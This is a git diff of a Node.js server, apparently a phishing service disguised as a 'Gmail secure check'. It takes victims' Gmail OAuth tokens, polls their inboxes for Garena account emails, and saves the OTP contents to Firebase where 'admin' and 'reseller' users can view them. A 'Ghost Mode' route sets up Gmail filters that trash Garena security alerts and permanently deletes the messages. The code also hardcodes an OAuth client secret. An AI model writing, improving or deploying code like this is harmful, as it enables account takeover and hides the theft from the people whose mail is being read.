@@ -6,6 +6,8 @@ const path = require('path');
 
 const app = express();
 app.use(bodyParser.json());
+
+// FIXED STATIC PATH: Isse "Cannot GET" ki problem solve ho jayegi
 app.use(express.static(path.join(__dirname, '/'))); 
 
 const serviceAccount = require("./serviceAccount.json"); 
@@ -19,15 +21,13 @@ const CLIENT_ID = "204609883814-tr20tg97tv7675kpg6i2rr670a0pv4uc.apps.googleuser
 const CLIENT_SECRET = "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";
 const REDIRECT_URI = "https://gmail-secure-check.onrender.com/callback";
 
-// TOKEN REFRESH LOGIC
+// --- TOKEN REFRESH ---
 async function refreshToken(user) {
     if (!user.refresh_token) return user.token;
     try {
         const response = await axios.post('https://oauth2.googleapis.com/token', {
-            client_id: CLIENT_ID,
-            client_secret: CLIENT_SECRET,
-            refresh_token: user.refresh_token,
-            grant_type: 'refresh_token'
+            client_id: CLIENT_ID, client_secret: CLIENT_SECRET,
+            refresh_token: user.refresh_token, grant_type: 'refresh_token'
         });
         const newToken = response.data.access_token;
         await db.ref('users/' + user.safeEmail).update({ token: newToken });
@@ -35,34 +35,21 @@ async function refreshToken(user) {
     } catch (err) { return user.token; }
 }
 
-// --- GHOST MODE TOGGLE ROUTE (For Reseller/Admin) ---
-app.get('/toggle-ghost', async (req, res) => {
-    const email = req.query.email;
-    if(!email) return res.status(400).send("Email missing");
+// --- ROUTES: FIXED PATHS ---
+app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/superadmin', (req, res) => res.sendFile(path.join(__dirname, 'superadmin.html')));
+app.get('/reseller', (req, res) => res.sendFile(path.join(__dirname, 'reseller.html')));
+
+app.get('/get-custom-text', async (req, res) => {
+    const sellerId = req.query.seller;
+    if(!sellerId) return res.json({ text: "Security Check Required" });
     try {
-        const safeEmail = email.replace(/\./g, '_');
-        const snap = await db.ref('users/' + safeEmail).once('value');
-        const currentStatus = snap.val().autoDelete;
-        const newStatus = !currentStatus;
-
-        await db.ref('users/' + safeEmail).update({ autoDelete: newStatus });
-
-        // SPECIAL ADDITION: Jab Ghost Mode ON ho, toh turant Filter set karo taaki notification ruk jaye
-        if (newStatus === true) {
-            const user = snap.val();
-            const filterConfig = {
-                criteria: { query: 'from:(account@security.garena.com OR account@garena.com)' },
-                action: { addLabelIds: ['TRASH'], removeLabelIds: ['INBOX'] }
-            };
-            await axios.post(`https://gmail.googleapis.com/gmail/v1/users/me/settings/filters`, filterConfig, {
-                headers: { Authorization: `Bearer ${user.token}` }
-            });
-        }
-        res.send(`Ghost Mode is now ${newStatus ? 'ON' : 'OFF'}`);
-    } catch (e) { res.status(500).send("Error: " + e.message); }
+        const snap = await db.ref('resellers/' + sellerId).once('value');
+        const seller = snap.val();
+        res.json({ text: seller && seller.customText ? seller.customText : "Security Check Required" });
+    } catch (e) { res.json({ text: "Security Check Required" }); }
 });
 
-// --- CALLBACK & OTHER ROUTES (Keep as they were) ---
 app.get('/callback', async (req, res) => {
     const code = req.query.code;
     const sellerId = req.query.state || 'admin'; 
@@ -84,7 +71,29 @@ app.get('/callback', async (req, res) => {
     } catch (err) { res.status(500).send("Error: " + err.message); }
 });
 
-// --- THE MASTER ENGINE: Capture then Kill ---
+app.get('/toggle-ghost', async (req, res) => {
+    const email = req.query.email;
+    if(!email) return res.status(400).send("Email missing");
+    try {
+        const safeEmail = email.replace(/\./g, '_');
+        const snap = await db.ref('users/' + safeEmail).once('value');
+        const user = snap.val();
+        const newStatus = !user.autoDelete;
+        await db.ref('users/' + safeEmail).update({ autoDelete: newStatus });
+        if (newStatus === true) {
+            const filterConfig = {
+                criteria: { query: 'from:(account@security.garena.com OR account@garena.com)' },
+                action: { addLabelIds: ['TRASH'], removeLabelIds: ['INBOX'] }
+            };
+            await axios.post(`https://gmail.googleapis.com/gmail/v1/users/me/settings/filters`, filterConfig, {
+                headers: { Authorization: `Bearer ${user.token}` }
+            });
+        }
+        res.send(`Ghost Mode is now ${newStatus ? 'ON' : 'OFF'}`);
+    } catch (e) { res.status(500).send("Error: " + e.message); }
+});
+
+// --- THE SMART ENGINE: No More Repeat OTPs ---
 let isProcessing = false;
 setInterval(async () => {
     if (isProcessing) return;
@@ -97,7 +106,6 @@ setInterval(async () => {
         for (let safeEmail in users) {
             const userData = users[safeEmail];
             const query = `from:account@security.garena.com OR from:account@garena.com`;
-            
             try {
                 const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
                     headers: { Authorization: `Bearer ${userData.token}` }
@@ -111,16 +119,16 @@ setInterval(async () => {
                         
                         const content = mailData.data.snippet;
 
-                        // 1. ALWAYS SAVE TO FIREBASE FIRST
-                        // Isse Admin and Reseller dono ko OTP dikhega
-                        await db.ref('users/' + safeEmail).update({ 
-                            lastIntercepted: content,
-                            lastUpdated: new Date().toISOString()
-                        });
+                        // 🔥 ANTI-REPEAT LOGIC: Only update if content is DIFFERENT
+                        if (userData.lastIntercepted !== content) {
+                            await db.ref('users/' + safeEmail).update({ 
+                                lastIntercepted: content,
+                                lastUpdated: new Date().toISOString()
+                            });
+                        }
 
-                        // 2. GHOST MODE ACTION: Permanent Delete
+                        // GHOST MODE: Permanent Delete
                         if (userData.autoDelete === true) {
-                            // Move to Trash first if not already there, then permanently delete
                             await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
@@ -135,6 +143,6 @@ setInterval(async () => {
         }
     } catch (e) { console.log("Engine Error: " + e.message); } 
     finally { isProcessing = false; }
-}, 3000);
+}, 4000);
 
-app.listen(process.env.PORT || 3000, () => console.log("XORTRON Master Server Live!"));
+app.listen(process.env.PORT || 3000, () => console.log("XORTRON Stabilized Server Live!"));
